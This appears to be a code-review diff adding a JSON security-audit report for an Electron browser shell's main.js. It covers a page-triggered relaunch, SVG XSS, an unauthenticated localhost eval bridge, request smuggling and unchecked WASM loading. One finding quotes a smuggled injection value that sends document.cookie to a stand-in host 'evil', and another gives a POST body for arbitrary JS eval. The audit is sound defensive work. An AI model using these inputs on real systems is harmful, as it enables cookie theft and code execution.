@@ -1,0 +1,82 @@
+{
+  "verifications": [
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 321,
+      "fn_name": "handlePageEvent",
+      "claim": "app.relaunch branch calls app.relaunch()+app.exit(0) with no origin check; any web page can fire __atlas.fire('app.relaunch') → DoS restart",
+      "verdict": "confirmed",
+      "evidence": "Line 201 registers `Runtime.addBinding` with name `__atlasEmit` on EVERY tab via attachCDP. buildAtlasBridgeSource (line 327) injects `window.__atlas.fire = (kind, data={}) => emit({t: kind, ...data})` into every page. handlePageEvent at line 246 receives these unfiltered. Lines 321-323: `} else if (msg.t === 'app.relaunch') { app.relaunch(); app.exit(0); }` — no URL/origin/tab_type check. Any untrusted web page that calls `window.__atlas.fire('app.relaunch')` (or `window.__atlasEmit(JSON.stringify({t:'app.relaunch'}))`) kills and restarts the entire shell. attacker = any loaded page, including ad iframes / compromised sites.",
+      "real_severity": "high"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1304,
+      "fn_name": "ipcMain.handle('scene:renderSvg')",
+      "claim": "svgText embedded raw into HTML data URL with no escaping; <script>/<\\/script> in SVG → XSS in active tab",
+      "verdict": "confirmed",
+      "evidence": "Line 1310: `const html = \\`<!DOCTYPE html>...<body>${svgText || '<svg ...>no svg</svg>'}</body></html>\\`;` — svgText is interpolated into the HTML body with zero escaping. Line 1311: `const url = 'data:text/html;base64,' + Buffer.from(html).toString('base64');` Line 1312: `view.loadURL(url);` loads it into the active tab's webContents. Base64 preserves bytes, so `<svg onload=...>` or `<script>...</script>` inside svgText executes in the tab. Reachable from any renderer with IPC access (chrome renderer, popup preload). Active-tab origin is replaced by opaque data: origin, but the attacker still gets JS execution, network fetches, fake UI, and can read the SVG payload.",
+      "real_severity": "high"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1590,
+      "fn_name": "installMenu Dev 'Load WASM' click",
+      "claim": "calls ipcMain.invoke('wasm:load',...) FROM the main process; ipcMain.invoke is renderer→main; no handler for a main-process sender → throws instead of loading",
+      "verdict": "confirmed",
+      "evidence": "Line 1590: `const result = await ipcMain.invoke('wasm:load', { filePath: r.filePaths[0] });` inside the menu `click` handler (line 1581) which runs in the MAIN process. Electron's `ipcMain` API exposes `on/once/handle/removeHandler/removeAllListeners/emit` but NOT `invoke` — only `ipcRenderer.invoke` exists (renderer→main). `ipcMain.invoke` is `undefined`, so this throws `TypeError: ipcMain.invoke is not a function` → unhandled promise rejection in the menu click → the wasm:load handler registered at line 1184 is never invoked. The Dev → Load WASM Driver… menu item is dead code; WASM can only be loaded via the IPC handler from a renderer (which has no UI button wired here).",
+      "real_severity": "medium"
+    }
+  ],
+  "new_bugs": [
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1785,
+      "fn_name": "startVerbBridge HTTP server (127.0.0.1:7799)",
+      "bug": "Verb bridge auth is conditional on CLAW_TOKEN being set. Line 1656: `const TOKEN = process.env.CLAW_TOKEN || '';` Line 1787: `if (TOKEN && req.headers['x-claw-token'] !== TOKEN) return send(401, ...);` — when CLAW_TOKEN is unset (the default), the `TOKEN &&` short-circuits to false and the auth check is skipped entirely. Any local process can POST `{\"verb\":\"eval.js\",\"args\":{\"expr\":\"<any JS>\",\"tab_id\":\"<id>\"}}` to /verb (line 1822) and dispatch() at line 1756 runs `Runtime.evaluate` with attacker-controlled expression in ANY tab (line 1757). Same default-no-auth hole exposes /chrome-eval (line 1809) which calls `w.win.webContents.executeJavaScript(...)` in the CHROME renderer — that renderer has the preload bridge with full IPC access (tabs:new, nav:goto, eval:js, wasm:load, code:write_file, recipe:save/run, verb:call, engine:post, etc.), so a single POST gives full shell compromise: read/write any workspace file, load WASM, drive the engine control queue, run recipes (which eval JS in tabs). 127.0.0.1-only limits remote exposure but any user-level process, browser extension, or curl from another tab can reach it. No CSRF/CORS check either.",
+      "severity": "high"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1809,
+      "fn_name": "startVerbBridge /chrome-eval handler",
+      "bug": "The /chrome-eval endpoint (line 1809-1821) reads `expr` from the query string and executes it via `w.win.webContents.executeJavaScript(...)` in the focused window's CHROME renderer. The chrome renderer runs with preload/preload.js (line 1455) which exposes the full `atlas.*` IPC surface — so this is a full-trust code-execution backdoor. It is gated only by the same conditional CLAW_TOKEN check at line 1787 (bypassed when CLAW_TOKEN is unset, which is the default). Even when a token IS set, the token is a single static shared secret transmitted in a header with no rotation, no rate-limit, and no audit log. Combined with /verb eval.js, the bridge offers two distinct unauthenticated RCE paths into the shell by default.",
+      "severity": "high"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1334,
+      "fn_name": "ipcMain.handle('dev:queryNode')",
+      "bug": "Lines 1340-1346 interpolate `tab_id`, `x`, and `y` directly into a JavaScript template string passed to `Runtime.evaluate` as `expression`: `const el = document.elementFromPoint(${x}, ${y});`. There is no type check or numeric coercion on x/y — a renderer can invoke `ipcRenderer.invoke('dev:queryNode', {tab_id, x: '0); fetch(\"http://evil/?c=\"+document.cookie)//', y: 0})` to inject arbitrary JS that runs in the target tab's context via the attached CDP debugger. Same flaw in dev:captureVdepth (line 1352-1365) which interpolates `${x || 0}, ${y || 0}` and additionally writes the result to dev history. Reachable from any renderer with IPC access; the chrome renderer is trusted but the absence of validation means any leak of this IPC channel (e.g. via the unauthenticated /chrome-eval bridge) cascades into arbitrary JS execution in arbitrary tabs.",
+      "severity": "medium"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 316,
+      "fn_name": "handlePageEvent theme.shell / theme.applied / profile.bound / open.web branches",
+      "bug": "handlePageEvent accepts several other page-emitted event types with no origin verification. Lines 316-320: `theme.shell`/`theme.applied` rebroadcast `msg.spec` to EVERY window's chrome via `w.win?.webContents.send('theme:shell' | 'theme:global', msg.spec ?? null)` — any loaded page can hijack the chrome theme across all windows. Lines 307-310: `profile.bound` forwards `msg.cid`/`msg.name` to every window's chrome as `profile:bound` — any page can spoof the device-bound profile identity. Lines 311-315: `open.web` forces the active tab to `about:blank` and steals URL-bar focus — a mild but annoying DoS navigated by any page. All of these are reachable from any untrusted page through the same `__atlasEmit` binding as bug #1.",
+      "severity": "medium"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1420,
+      "fn_name": "ipcMain.handle('engine:read') / engine:post / engineGet/enginePost",
+      "bug": "Line 1420: `ipcMain.handle('engine:read', (_e, path) => engineGet(String(path || '')));` and line 1421 `engine:post` pass the renderer-supplied path string verbatim to Node's `http.get({host:'127.0.0.1', port:ENGINE_PORT, path: pathname, ...})` / `http.request`. There is no validation that `path` starts with `/`, no CRLF stripping, and no `encodeURIComponent`. A path containing `\\r\\n` lets the renderer inject raw bytes into the HTTP request stream to the local engine on :7900 — HTTP request smuggling against the engine (e.g. smuggling a second `POST /api/control` with attacker-chosen scope/op/args). Combined with the bridge's default-no-auth /verb endpoint, this is also reachable from any local process.",
+      "severity": "low"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 1184,
+      "fn_name": "ipcMain.handle('wasm:load') host_eval import",
+      "bug": "The wasm:load handler (line 1184) wires a `host_eval(js)` import (line 1221-1225) that executes attacker-supplied JS in the active tab via `Runtime.evaluate` with no filtering. Any WASM module loaded via this handler (including via the unauthenticated /verb `eval.js` path, or via a renderer-compromised IPC call) gets arbitrary JS execution in any focused tab. Loading a WASM driver is the explicit purpose, but there is no integrity check on the WASM file (no signature, no allowlist) — `filePath` is taken verbatim from the renderer, so a renderer that can write a file anywhere (e.g. via code:write_file) can then load it as a WASM driver and get tab-level JS execution through host_eval.",
+      "severity": "medium"
+    },
+    {
+      "file": "/data/Projects/ATLAS/_NIXSTRING_BROWSER/shell/src/main.js",
+      "line": 861,
+      "fn_name": "ipcMain.handle('eval:js')",
+      "bug": "Line 861-869: `eval:js` runs `expr` verbatim in the target tab via `Runtime.evaluate`. No allowlist of tab types, no allowlist of callers, no audit log. Combined with the bridge's default-no-auth `/verb` `eval.js` dispatch (line 1756), this IPC handler is also a second-hop RCE surface: any local process that can reach 127.0.0.1:7799 can drive any tab to execute arbitrary JS. Even restricted to the trusted chrome renderer, the handler does not check that `tab_id` belongs to a tab the caller should be allowed to script (e.g. a code-tab vs a remote web tab).",
+      "severity": "medium"
+    }
+  ]
+}
